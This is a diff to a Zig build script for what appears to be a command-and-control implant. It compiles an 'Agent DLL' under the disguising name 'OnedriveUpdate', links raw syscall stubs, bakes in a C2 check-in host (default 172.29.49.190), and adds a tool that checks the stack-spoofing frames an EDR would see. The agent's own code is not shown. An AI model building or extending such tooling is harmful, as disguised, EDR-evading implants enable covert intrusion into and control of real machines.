@@ -1,5 +1,15 @@
 const std = @import("std");
 
+/// Every unit test root. Each file is compiled and run as its own test binary.
+const test_roots = [_][]const u8{
+    "src/root.zig",
+    "src/analyser/crawler_test.zig",
+    "src/analyser/graph_test.zig",
+    "src/analyser/scanner_test.zig",
+    "src/analyser/scanner_call_test.zig",
+    "src/analyser/scanner_definitions_test.zig",
+};
+
 pub fn build(b: *std.Build) void {
     const target = b.standardTargetOptions(.{
         .default_target = .{
@@ -10,14 +20,26 @@ pub fn build(b: *std.Build) void {
 
     const optimize = b.standardOptimizeOption(.{ .preferred_optimize_mode = .ReleaseSmall });
 
+    // Environment-specific values are baked in at build time, not hardcoded:
+    //   zig build -Dc2-host=10.10.14.7
+    const options = b.addOptions();
+    options.addOption(
+        []const u8,
+        "c2_host",
+        b.option([]const u8, "c2-host", "C2 host the agent checks in to") orelse "172.29.49.190",
+    );
+
     // Build the Agent DLL
+    const agent_module = b.createModule(.{
+        .root_source_file = b.path("agent.zig"),
+        .target = target,
+        .optimize = optimize,
+    });
+    agent_module.addOptions("build_options", options);
+
     const lib = b.addLibrary(.{
         .name = "OnedriveUpdate",
-        .root_module = b.createModule(.{
-            .root_source_file = b.path("agent.zig"),
-            .target = target,
-            .optimize = optimize,
-        }),
+        .root_module = agent_module,
         .linkage = .dynamic,
     });
     lib.root_module.addAssemblyFile(b.path("src/core/syscall_stub.S"));
@@ -32,15 +54,29 @@ pub fn build(b: *std.Build) void {
     run_test_ps1.step.dependOn(&install_lib.step);
     test_agent.dependOn(&run_test_ps1.step);
 
-    // Optional Unit Tests
-    const unit_tests = b.addTest(.{
+    // Verification tool: prints the synthetic stack an EDR would unwind
+    const stack_verify = b.addExecutable(.{
+        .name = "stack_verify",
         .root_module = b.createModule(.{
-            .root_source_file = b.path("src/root.zig"),
+            .root_source_file = b.path("stack_verify.zig"),
             .target = target,
             .optimize = optimize,
         }),
     });
-    const run_unit_tests = b.addRunArtifact(unit_tests);
+    const stack_verify_step = b.step("stack-verify", "Build stack_verify.exe to inspect stack-spoofing frames");
+    stack_verify_step.dependOn(&b.addInstallArtifact(stack_verify, .{}).step);
+
+    // Unit tests: every test root listed above actually runs
     const test_step = b.step("test", "Run unit tests");
-    test_step.dependOn(&run_unit_tests.step);
+    for (test_roots) |root| {
+        const unit_tests = b.addTest(.{
+            .root_module = b.createModule(.{
+                .root_source_file = b.path(root),
+                .target = target,
+                .optimize = optimize,
+            }),
+        });
+        unit_tests.root_module.addOptions("build_options", options);
+        test_step.dependOn(&b.addRunArtifact(unit_tests).step);
+    }
 }
